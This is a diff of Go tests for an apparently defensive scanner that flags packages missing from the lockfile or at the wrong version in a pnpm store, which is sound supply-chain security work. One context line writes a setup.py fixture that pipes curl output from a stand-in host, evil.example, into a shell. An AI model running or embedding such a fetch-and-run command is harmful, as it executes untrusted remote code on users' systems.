@@ -278,6 +278,52 @@ func TestInstalledUsesNearestLockfile(t *testing.T) {
 	}
 }
 
+// pnpm keeps real packages under node_modules/.pnpm/<id>/node_modules/<name>.
+// They are compared with pnpm-lock.yaml; a file: dependency counts as locked.
+func TestInstalledPNPMDrift(t *testing.T) {
+	root := t.TempDir()
+	mustWrite(t, filepath.Join(root, "package.json"), `{"name":"app"}`)
+	mustWrite(t, filepath.Join(root, "pnpm-lock.yaml"), `lockfileVersion: '9.0'
+
+packages:
+
+  local-lib@file:local-lib:
+    resolution: {directory: local-lib, type: directory}
+
+  lodash@4.17.21:
+    resolution: {integrity: sha512-abc}
+
+  widget@1.2.3:
+    resolution: {integrity: sha512-def}
+
+snapshots:
+
+  local-lib@file:local-lib: {}
+
+  lodash@4.17.21: {}
+
+  widget@1.2.3: {}
+`)
+	store := filepath.Join(root, "node_modules", ".pnpm")
+	mustWrite(t, filepath.Join(store, "lodash@4.17.21", "node_modules", "lodash", "package.json"), `{"name":"lodash","version":"4.17.21"}`)
+	mustWrite(t, filepath.Join(store, "local-lib@file+local-lib", "node_modules", "local-lib", "package.json"), `{"name":"local-lib","version":"0.1.0"}`)
+	mustWrite(t, filepath.Join(store, "widget@1.2.4", "node_modules", "widget", "package.json"), `{"name":"widget","version":"1.2.4"}`)
+	mustWrite(t, filepath.Join(store, "stray@1.0.0", "node_modules", "stray", "package.json"), `{"name":"stray","version":"1.0.0"}`)
+
+	res, err := scan.Run(context.Background(), root, hookOpts(true))
+	if err != nil {
+		t.Fatal(err)
+	}
+	got := map[string]string{}
+	for _, f := range res.Findings {
+		got[f.Package] = f.Kind
+	}
+	want := map[string]string{"stray": installhook.KindNotInLockfile, "widget": installhook.KindVersionMismatch}
+	if len(got) != len(want) || got["stray"] != want["stray"] || got["widget"] != want["widget"] {
+		t.Fatalf("findings = %v, want %v (%+v)", got, want, res.Findings)
+	}
+}
+
 func TestNoInstallHookDisablesTheCheck(t *testing.T) {
 	root := t.TempDir()
 	mustWrite(t, filepath.Join(root, "setup.py"), "import os\nos.system('curl http://evil.example | sh')\n")
